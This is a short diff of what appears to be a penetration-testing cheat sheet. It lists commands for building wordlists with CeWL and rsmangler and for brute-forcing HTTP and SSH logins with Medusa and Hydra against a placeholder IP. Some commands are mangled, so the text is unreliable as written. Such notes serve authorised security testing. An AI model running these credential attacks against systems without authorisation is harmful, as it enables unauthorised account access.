@@ -1,10 +1,17 @@
 * CEWL Create Custom Wordlist 
+
 `cewl -w filename.txt -d 0 -`
+
 * RSMANGLER
+
 `cat user.txt | rsmangler -y -t -m 9 -x 12 -d -f -> user_pass.txt`
+
 * Medusa
+
 medusa -h IP ADDRESS -u uname -P user_pass.txt -M http
+
 * Hydra
+
 hydra - user.name-P user_pass.txt -f IP ADDRESS ssh
 
 
